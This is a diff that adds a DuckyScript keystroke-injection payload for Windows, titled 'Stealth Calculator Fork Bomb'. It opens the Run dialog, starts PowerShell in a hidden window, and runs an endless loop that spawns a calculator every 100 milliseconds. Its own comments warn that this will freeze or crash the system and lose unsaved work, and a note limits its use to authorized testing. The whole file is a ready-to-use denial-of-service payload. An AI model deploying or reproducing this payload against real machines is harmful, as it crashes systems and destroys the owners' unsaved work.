@@ -1,0 +1,16 @@
+REM Stealth Calculator Fork Bomb
+REM WARNING: EXTREMELY DESTRUCTIVE! WILL CRASH THE SYSTEM!
+REM Spawns calculators from hidden PowerShell window
+REM Target: Windows
+REM NOTE: ONLY use on systems you own or have explicit authorization to test
+REM WILL CAUSE SYSTEM FREEZE/CRASH - UNSAVED WORK WILL BE LOST!
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING powershell -WindowStyle Hidden
+ENTER
+DELAY 1000
+REM Spawn calculators from hidden window
+STRING while($true){Start-Process calc -WindowStyle Normal; Start-Sleep -Milliseconds 100}
+ENTER
